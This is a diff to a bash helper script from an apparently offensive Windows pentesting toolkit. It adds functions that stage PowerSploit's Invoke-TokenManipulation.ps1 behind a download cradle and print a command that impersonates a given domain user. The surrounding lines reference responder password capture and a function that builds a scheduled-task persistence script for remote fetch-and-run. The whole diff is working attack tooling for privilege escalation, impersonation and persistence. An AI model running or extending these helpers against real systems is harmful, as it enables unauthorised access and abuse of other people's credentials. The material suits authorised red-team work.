@@ -3,6 +3,7 @@ SCRIPTDIR=$(dirname "${BASH_SOURCE[0]}")
 source "$SCRIPTDIR/.env"
 source "$SCRIPTDIR/windows_build_tools.sh"
 source "$SCRIPTDIR/injection.sh"
+source "$SCRIPTDIR/impersonation.sh"
 
 windows_escalate_strategy() {
     echo "If access is not powershell (net cat, winrm), try to get the password via responder"
@@ -850,4 +851,26 @@ Register-ScheduledTask -Action \$SAction -Trigger \$Trigger -Principal \$Princip
     echo "$powershell_command" > schedule_$task_name.ps1
     output_cmd=$(generate_iwr_cradle "schedule_$task_name.ps1")
     echo "$output_cmd"
+}
+
+download_token_manipulation() {
+    local psfile="/usr/share/windows-resources/powersploit/Exfiltration/Invoke-TokenManipulation.ps1"
+    local psfile_basename="$(basename "$psfile")"
+    echo "Checking for $psfile_basename"
+    if [[ ! -f "$psfile_basename" ]]; then
+        cp "$psfile" "$psfile_basename"
+    fi
+    generate_iwr_cradle "$psfile_basename"
+}
+
+get_impersonation_token_manipulation() {
+    if [[ -z $username ]]; then
+        echo "Username is not set"
+        return 1
+    fi
+    if [[ -z $domain ]]; then
+        echo "Domain is not set"
+        return 1
+    fi
+    echo "Invoke-TokenManipulation -ImpersonateUser $domain\\$username"
 }
